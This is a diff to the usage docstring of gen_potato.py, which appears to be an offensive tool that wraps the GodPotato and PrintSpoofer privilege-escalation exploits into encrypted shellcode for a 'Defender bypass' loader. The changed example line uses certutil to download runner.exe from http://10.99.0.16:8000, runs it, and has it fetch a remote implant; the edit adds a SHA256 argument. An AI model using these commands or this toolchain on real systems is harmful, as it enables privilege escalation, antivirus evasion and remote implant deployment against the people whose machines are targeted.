@@ -7,7 +7,7 @@ The shellcode is then loadable via runner.exe for Defender bypass.
 Usage:
   gen_potato.py -p GodPotato -c "cmd /c whoami" -o /workspace/godpotato.enc
   gen_potato.py -p PrintSpoofer -c "cmd /c whoami" -o /workspace/printspoofer.enc
-  gen_potato.py -p GodPotato -c "cmd /c certutil -urlcache -split -f http://10.99.0.16:8000/runner.exe %TEMP%\\r.exe && %TEMP%\\r.exe -remote http://10.99.0.16:8000/implant.enc"
+  gen_potato.py -p GodPotato -c "cmd /c certutil -urlcache -split -f http://10.99.0.16:8000/runner.exe %TEMP%\\r.exe && %TEMP%\\r.exe -remote http://10.99.0.16:8000/implant.enc -sha256 <ENC_SHA256>"
 """
 
 import argparse
